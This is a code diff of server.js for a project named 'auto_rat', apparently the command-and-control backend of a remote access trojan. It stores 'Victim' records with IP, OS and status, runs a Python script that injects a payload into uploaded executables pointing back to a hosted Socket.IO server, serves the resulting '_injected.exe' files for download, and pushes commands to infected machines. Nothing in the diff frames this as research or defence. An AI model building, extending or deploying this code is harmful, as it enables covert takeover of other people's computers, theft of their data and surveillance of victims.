@@ -1,3 +1,4 @@
+// server.js
 const express = require('express');
 const http = require('http');
 const { Server } = require('socket.io');
@@ -5,18 +6,19 @@ const mongoose = require('mongoose');
 const multer = require('multer');
 const { exec } = require('child_process');
 const path = require('path');
-require('dotenv').config();
+const fs = require('fs');
 
 const app = express();
 const server = http.createServer(app);
-const io = new Server(server, { cors: { origin: "*" } });
+const io = new Server(server, {
+  cors: { origin: "*" } 
+});
 
 // MongoDB Connection
 mongoose.connect(process.env.MONGO_URI || 'mongodb://localhost:27017/auto_rat', {
   useNewUrlParser: true,
   useUnifiedTopology: true
-}).then(() => console.log("MongoDB Connected"))
-  .catch(err => console.log(err));
+});
 
 // Schema
 const VictimSchema = new mongoose.Schema({
@@ -25,13 +27,14 @@ const VictimSchema = new mongoose.Schema({
   os: String,
   ip: String,
   lastSeen: { type: Date, default: Date.now },
-  status: { type: String, default: 'Active' }
+  status: { type: String, default: 'Active' },
+  commands: [{ type: String }] 
 });
 const Victim = mongoose.model('Victim', VictimSchema);
 
-// Multer Setup
+// Multer Setup for Uploads
 const storage = multer.diskStorage({
-  destination: './payloads/',
+  destination: './uploads/',
   filename: (req, file, cb) => {
     cb(null, Date.now() + '-' + file.originalname);
   }
@@ -39,22 +42,48 @@ const storage = multer.diskStorage({
 const upload = multer({ storage });
 
 app.use(express.json());
-app.use('/uploads', express.static('payloads'));
+app.use('/uploads', express.static('uploads'));
+
+// Helper to ensure directories exist
+const ensureDir = (dirPath) => {
+  if (!fs.existsSync(dirPath)) {
+    fs.mkdirSync(dirPath, { recursive: true });
+  }
+};
+
+ensureDir('./payloads');
 
 // Routes
 app.post('/upload', upload.single('file'), async (req, res) => {
   if (!req.file) return res.status(400).send('No file uploaded');
   
-  const payloadPath = path.join(__dirname, 'payloads', `${Date.now()}_injected.exe`);
+  const payloadDir = path.resolve(__dirname, 'payloads');
+  ensureDir(payloadDir);
   
-  exec(`python3 ${path.join(__dirname, 'inject_payload.py')} ${req.file.path} ${process.env.SOCKET_IO_URL || 'ws://localhost:3000'} ${payloadPath}`, (error, stdout, stderr) => {
+  const payloadPath = path.join(payloadDir, `${Date.now()}_injected.exe`);
+  
+  // Use the Render URL for Socket.IO connection from the victim
+  // Replace with your actual Netlify/Render URLs if different
+  const socketIoUrl = process.env.SOCKET_IO_URL || 'wss://auto-rat-backend.onrender.com';
+  
+  // Call Python script to inject payload
+  const pythonScript = path.join(__dirname, 'inject_payload.py');
+  
+  exec(`python3 "${pythonScript}" "${req.file.path}" "${socketIoUrl}" "${payloadPath}"`, (error, stdout, stderr) => {
     if (error) {
       console.error(`Injection error: ${error.message}`);
+      console.error(`stderr: ${stderr}`);
       return res.status(500).send('Injection failed');
     }
+    
+    // Clean up the temporary uploaded file
+    fs.unlink(req.file.path, (err) => {
+      if (err) console.error(`Error cleaning up temp file: ${err.message}`);
+    });
+
     res.json({ 
       message: 'Payload generated successfully', 
-      downloadUrl: `/uploads/${path.basename(payloadPath)}` 
+      downloadUrl: `/payloads/${path.basename(payloadPath)}` 
     });
   });
 });
@@ -74,6 +103,9 @@ app.post('/commands/:id', async (req, res) => {
   io.to(victim.socketId).emit('receive-command', command);
   res.json({ success: true });
 });
+
+// Serve the generated payloads
+app.use('/payloads', express.static(path.join(__dirname, 'payloads')));
 
 // Socket.io Handling
 io.on('connection', (socket) => {
@@ -108,7 +140,14 @@ io.on('connection', (socket) => {
       io.emit('update-victims');
     }
   });
+
+  socket.on('victim-report', (data) => {
+    console.log(`Report from ${socket.id}:`, data);
+  });
 });
 
 const PORT = process.env.PORT || 3000;
-server.listen(PORT, () => console.log(`Server running on port ${PORT}`));
+server.listen(PORT, () => {
+  console.log(`Server running on port ${PORT}`);
+  console.log(`Socket.IO URL: wss://auto-rat-backend.onrender.com`);
+});
